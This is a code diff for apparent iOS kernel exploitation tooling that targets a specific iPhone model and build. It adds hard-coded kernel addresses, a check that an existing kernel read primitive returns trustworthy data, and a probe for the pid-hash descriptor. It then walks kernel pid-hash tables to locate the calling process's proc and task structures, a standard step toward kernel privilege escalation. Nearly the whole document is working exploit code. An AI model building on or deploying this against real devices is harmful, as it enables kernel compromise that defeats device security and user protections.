@@ -8,6 +8,14 @@
 
 // ---- 24B119 / T8110 (iPhone14,2) constants, mirrored from KProbe/main.m ----
 #define TW_PID_HASH_DESC_BASE  0xfffffff00adf42d8ULL
+#define TW_DATA_LANDMARK_BASE  0xfffffff00ad20000ULL
+#define TW_DATA_LANDMARK_TEXT  "Reading startup extensions."
+// Runtime hint supplied for the read-only desc window probe. A real descriptor
+// carries a small shift (0x000c..0x0038) in bits[63:48]; a window hit tells us
+// TW_PID_HASH_DESC_BASE is off by a constant rather than kread being broken.
+#define TW_DESC_WINDOW_HINT    0xfffffff03fac42d8ULL
+#define TW_DESC_HI16_LO        0x000cULL
+#define TW_DESC_HI16_HI        0x0038ULL
 #define TW_PROC_PROC_RO_OFF    0x18ULL
 #define TW_PROC_RO_TASK_OFF    0x08ULL
 #define TW_PROC_PID_OFF        0x60ULL
@@ -131,64 +139,157 @@ static uint32_t tw_pid_hash(uint32_t pid) {
     return pid;
 }
 
-// Resolve the calling process' proc / proc_ro / task through the kernel's
-// pid-hash bucket table. Same walk as ktask_from_pid() in main.m.
-static BOOL tw_resolve_self(uint64_t *out_proc, uint64_t *out_proc_ro, uint64_t *out_task) {
-    uint64_t desc = 0;
-    // --- landmark: is kread trustworthy on __DATA at all? ---
-    // 0xfffffff00ad20000 holds "Reading startup extensions." in the static image,
-    // so the first 8 bytes must come back as "Reading " (LE 0x20676e6964616552).
-    {
-        uint64_t lm_addr = 0xfffffff00ad20000ULL + g_slide;
-        uint64_t lm = 0;
-        if (tw_read64(lm_addr, &lm)) {
-            tw_log(@"[TWLANDMARK] addr=0x%llx val=0x%016llx expect=0x20676e6964616552 %@",
-                   lm_addr, lm, (lm == 0x20676e6964616552ULL) ? @"PASS" : @"MISMATCH");
-        } else {
-            tw_log(@"[TWLANDMARK] read failed addr=0x%llx", lm_addr);
-        }
+// Descriptor candidates discovered by the read-only window probe, plus the
+// static base and the caller-supplied runtime hint. phase1 consumes this list.
+#define TW_DESC_CAND_CAP 16
+static uint64_t g_descCand[TW_DESC_CAND_CAP];
+static unsigned g_descCandCount;
+
+static void tw_add_desc_cand(uint64_t addr) {
+    for (unsigned i = 0; i < g_descCandCount; i++) {
+        if (g_descCand[i] == addr) return;
     }
-    tw_ckpt("PENDING phase=1 field=pid_hash_desc addr=0x%llx", TW_PID_HASH_DESC_BASE + g_slide);
-    if (!tw_read64(TW_PID_HASH_DESC_BASE + g_slide, &desc) || !desc) return NO;
-    unsigned shift = (unsigned)((desc >> 48) & 0xff);
-    if (shift < 32 || shift > 55) {
-        tw_log(@"pid-hash shift invalid %u (whitelist 32..55)", shift);
+    if (g_descCandCount < TW_DESC_CAND_CAP) g_descCand[g_descCandCount++] = addr;
+}
+
+static BOOL tw_desc_hi16_small(uint64_t v) {
+    uint64_t hi16 = (v >> 48) & 0xffffULL;
+    return hi16 >= TW_DESC_HI16_LO && hi16 <= TW_DESC_HI16_HI;
+}
+
+// ---- read-only verification 1: __DATA landmark ----
+// 0xfffffff00ad20000 holds "Reading startup extensions." in the static image
+// (kernelcache __KLDDATA file offset 0x3d1c000). Runtime address is +slide.
+// PASS   -> kread is trustworthy on __DATA, so phase1 failure is an offset problem.
+// MISMATCH -> kread on __DATA is unreliable; repair the read channel first.
+static BOOL tw_verify_data_landmark(void) {
+    uint64_t addr = TW_DATA_LANDMARK_BASE + g_slide;
+    char buf[32] = {0};
+    size_t n = sizeof(TW_DATA_LANDMARK_TEXT) - 1;
+    tw_ckpt("PENDING phase=0.5 field=data_landmark addr=0x%llx", addr);
+    int st = tw_read(addr, buf, n);
+    if (st != KRWStatusOK) {
+        tw_log(@"[TWLANDMARK] addr=0x%llx READ FAILED st=%d err=%@ -> __DATA 不可靠，先修读通道",
+               addr, st, krw_last_error());
+        tw_ckpt("FAIL phase=0.5 landmark read st=%d", st);
         return NO;
     }
+    uint64_t q = 0;
+    memcpy(&q, buf, 8);
+    BOOL ok = (memcmp(buf, TW_DATA_LANDMARK_TEXT, n) == 0);
+    tw_log(@"[TWLANDMARK] addr=0x%llx qword=0x%016llx expect=0x20676e6964616552 text=\"%.27s\" -> %@",
+           addr, (unsigned long long)q, buf,
+           ok ? @"PASS (kread 对 __DATA 可信；phase1 属偏移问题)" :
+                @"MISMATCH (kread 对 __DATA 不可靠，先修读通道)");
+    tw_ckpt("%s phase=0.5 landmark qword=0x%016llx", ok ? "PASS" : "FAIL",
+            (unsigned long long)q);
+    return ok;
+}
+
+// ---- read-only verification 2: descriptor window probe ----
+// Probe -0x8000/+0x4000/+0x8000 around the runtime hint 0xfffffff03fac42d8
+// (and around TW_PID_HASH_DESC_BASE + slide when different). A real desc has a
+// small shift in bits[63:48] (0x000c..0x0038). Hit -> desc base is off by a
+// constant; all 0xff37... -> kread values are not trustworthy.
+static void tw_verify_desc_window(void) {
+    static const long long woffs[3] = { -0x8000LL, 0x4000LL, 0x8000LL };
+    uint64_t bases[2] = { TW_DESC_WINDOW_HINT, TW_PID_HASH_DESC_BASE + g_slide };
+    int smallHits = 0, ff37Hits = 0, reads = 0;
+
+    for (int bi = 0; bi < 2; bi++) {
+        if (bi == 1 && bases[1] == bases[0]) continue;
+        for (int wi = 0; wi < 3; wi++) {
+            uint64_t wa = (uint64_t)((long long)bases[bi] + woffs[wi]);
+            uint64_t wv = 0;
+            tw_ckpt("PENDING phase=0.5 field=desc_window bi=%d off=%+lld addr=0x%llx",
+                    bi, woffs[wi], wa);
+            if (!tw_read64(wa, &wv)) {
+                tw_log(@"[TWWINDOW] base=0x%llx off=%+lld addr=0x%llx READ FAILED err=%@",
+                       bases[bi], woffs[wi], wa, krw_last_error());
+                continue;
+            }
+            uint64_t hi16 = (wv >> 48) & 0xffffULL;
+            BOOL small = tw_desc_hi16_small(wv);
+            reads++;
+            if (small) { smallHits++; tw_add_desc_cand(wa); }
+            if (hi16 == 0xff37ULL) ff37Hits++;
+            tw_log(@"[TWWINDOW] base=0x%llx off=%+lld addr=0x%llx val=0x%016llx hi16=0x%04llx %@",
+                   bases[bi], woffs[wi], wa, (unsigned long long)wv,
+                   (unsigned long long)hi16, small ? @"SMALL(desc candidate)" : @"");
+        }
+    }
+    if (smallHits > 0) {
+        tw_log(@"[TWWINDOW] VERDICT: small hi16 in 0x%04llx..0x%04llx (%d hit) -> TW_PID_HASH_DESC_BASE 偏了；候选已加入 phase1",
+               TW_DESC_HI16_LO, TW_DESC_HI16_HI, smallHits);
+        tw_ckpt("PASS phase=0.5 window small_hits=%d", smallHits);
+    } else if (reads > 0 && ff37Hits == reads) {
+        tw_log(@"[TWWINDOW] VERDICT: all 0xff37... (%d/%d) -> 读数不可靠", ff37Hits, reads);
+        tw_ckpt("FAIL phase=0.5 window all_ff37 reads=%d", reads);
+    } else {
+        tw_log(@"[TWWINDOW] VERDICT: no small hi16 (%d reads, %d ff37)", reads, ff37Hits);
+        tw_ckpt("FAIL phase=0.5 window no_small hits=%d", smallHits);
+    }
+}
+
+// Resolve the calling process' proc / proc_ro / task through the kernel's
+// pid-hash bucket table. Same walk as ktask_from_pid() in main.m, but tries
+// every read-only descriptor candidate collected in phase 0.5.
+static BOOL tw_resolve_self(uint64_t *out_proc, uint64_t *out_proc_ro, uint64_t *out_task) {
+    uint64_t kbase = 0xfffffff007004000ULL + g_slide;
+    uint64_t descAddr = TW_PID_HASH_DESC_BASE + g_slide;
+    uint64_t desc = 0;
+    BOOL found = NO;
+
+    tw_add_desc_cand(descAddr);
+    tw_add_desc_cand(TW_DESC_WINDOW_HINT);
+
+    for (unsigned ci = 0; ci < g_descCandCount; ci++) {
+        uint64_t ca = g_descCand[ci];
+        uint64_t d = 0;
+        tw_ckpt("PENDING phase=1 field=pid_hash_desc cand=%u addr=0x%llx", ci, ca);
+        if (!tw_read64(ca, &d) || !d) continue;
+        if (!tw_desc_hi16_small(d)) {
+            tw_log(@"[TWDESC] cand=%u addr=0x%llx desc=0x%016llx hi16=0x%04llx missing small shift",
+                   ci, ca, (unsigned long long)d, (unsigned long long)((d >> 48) & 0xffffULL));
+            continue;
+        }
+        unsigned shift = (unsigned)((d >> 48) & 0xff);
+        uint64_t mask = UINT64_MAX >> shift;
+        uint64_t table = d | 0x00ff000000000000ULL;
+        // gate 1/2/3: shift, mask whitelist, table range+alignment.
+        // Nothing reaches the transport unless all three pass, so an unparsable
+        // desc can no longer turn into a kernel data abort in the aperture map.
+        if (shift < 32 || shift > 55 ||
+            (mask != 0xffULL && mask != 0x1ffULL && mask != 0x3ffULL &&
+             mask != 0x7ffULL && mask != 0xfffULL) ||
+            !tw_is_kptr(table) || table < kbase || table >= kbase + 0x40000000ULL ||
+            (table & 7ULL) != 0) {
+            tw_log(@"[TWGATE] cand=%u addr=0x%llx FAIL desc=0x%016llx shift=%u mask=0x%llx table=0x%llx kbase=0x%llx",
+                   ci, ca, (unsigned long long)d, shift, (unsigned long long)mask,
+                   (unsigned long long)table, (unsigned long long)kbase);
+            continue;
+        }
+        tw_log(@"[TWDESC] cand=%u addr=0x%llx desc=0x%016llx shift=%u mask=0x%llx table=0x%llx SELECTED",
+               ci, ca, (unsigned long long)d, shift, (unsigned long long)mask,
+               (unsigned long long)table);
+        descAddr = ca;
+        desc = d;
+        found = YES;
+        break;
+    }
+    if (!found) {
+        tw_log(@"[TWDESC] FAIL: no valid pid-hash descriptor in %u candidates", g_descCandCount);
+        return NO;
+    }
+
+    unsigned shift = (unsigned)((desc >> 48) & 0xff);
     uint64_t mask = UINT64_MAX >> shift;
     uint64_t table = desc | 0x00ff000000000000ULL;
     uint64_t index = tw_pid_hash((uint32_t)getpid()) & mask;
+    tw_log(@"[TWGATE] desc_addr=0x%llx desc=0x%llx shift=%u mask=0x%llx table=0x%llx index=0x%llx kbase=0x%llx",
+           descAddr, (unsigned long long)desc, shift, (unsigned long long)mask,
+           (unsigned long long)table, (unsigned long long)index, (unsigned long long)kbase);
 
-    // gate 1/2/3: shift whitelist, mask whitelist, table range+alignment.
-    // Nothing reaches the transport unless all three pass, so an unparsable
-    // desc can no longer turn into a kernel data abort in the aperture map.
-    uint64_t kbase = 0xfffffff007004000ULL + g_slide;
-    tw_log(@"[TWGATE] desc=0x%llx shift=%u mask=0x%llx table=0x%llx index=0x%llx kbase=0x%llx",
-           desc, shift, mask, table, index, kbase);
-    if (mask != 0xffULL && mask != 0x1ffULL && mask != 0x3ffULL &&
-        mask != 0x7ffULL && mask != 0xfffULL) {
-        tw_log(@"[TWGATE] FAIL mask not in whitelist mask=0x%llx", mask);
-        return NO;
-    }
-    if (!tw_is_kptr(table) || table < kbase || table >= kbase + 0x40000000ULL ||
-        (table & 7ULL) != 0) {
-        tw_log(@"[TWGATE] FAIL table out of range or unaligned table=0x%llx index=0x%llx",
-               table, index);
-        // --- window probe: is the desc slot itself off by a constant? ---
-        // A real desc has a small shift in bits[63:48] (0x000c..0x0038).
-        static const long long woffs[3] = { -0x8000, 0x4000, 0x8000 };
-        for (int wi = 0; wi < 3; wi++) {
-            uint64_t wa = (uint64_t)((long long)(TW_PID_HASH_DESC_BASE + g_slide) + woffs[wi]);
-            uint64_t wv = 0;
-            if (tw_read64(wa, &wv)) {
-                tw_log(@"[TWWINDOW] off=%+lld addr=0x%llx val=0x%016llx hi16=0x%04llx",
-                       woffs[wi], wa, wv, (unsigned long long)((wv >> 48) & 0xffffULL));
-            } else {
-                tw_log(@"[TWWINDOW] off=%+lld addr=0x%llx read failed", woffs[wi], wa);
-            }
-        }
-        return NO;
-    }
     uint64_t link = 0;
     tw_ckpt("PENDING phase=1 field=bucket_head addr=0x%llx", table + index * 8);
     if (!tw_read64(table + index * 8, &link) || !link) return NO;
@@ -217,6 +318,7 @@ int tw_run(uint64_t kernelSlide, krw_log_block_t log) {
     g_slide = kernelSlide;
     g_log = log;
     g_reads_ok = 0; g_reads_fail = 0; g_window_reads = 0;
+    g_descCandCount = 0;
 
     tw_load_cfg();
 
@@ -246,6 +348,17 @@ int tw_run(uint64_t kernelSlide, krw_log_block_t log) {
         tw_ckpt("ABORT phase=0 ok=%d magic=0x%08x", ok, magic);
         if (g_fd >= 0) { close(g_fd); g_fd = -1; }
         return 1;
+    }
+
+    // ---- phase 0.5: read-only dynamic infrastructure diagnostics ----
+    // Both checks use krw_kreadbuf() only; neither writes to kernel memory.
+    BOOL landmarkOK = tw_verify_data_landmark();
+    tw_verify_desc_window();
+    if (!landmarkOK) {
+        tw_log(@"phase0.5 FAILED: __DATA landmark mismatch; kread unreliable, repair read channel before phase1");
+        tw_ckpt("ABORT phase=0.5 landmark_unreliable");
+        if (g_fd >= 0) { close(g_fd); g_fd = -1; }
+        return 5;
     }
 
     // ---- phase 1: resolve self task, validate back-references ----
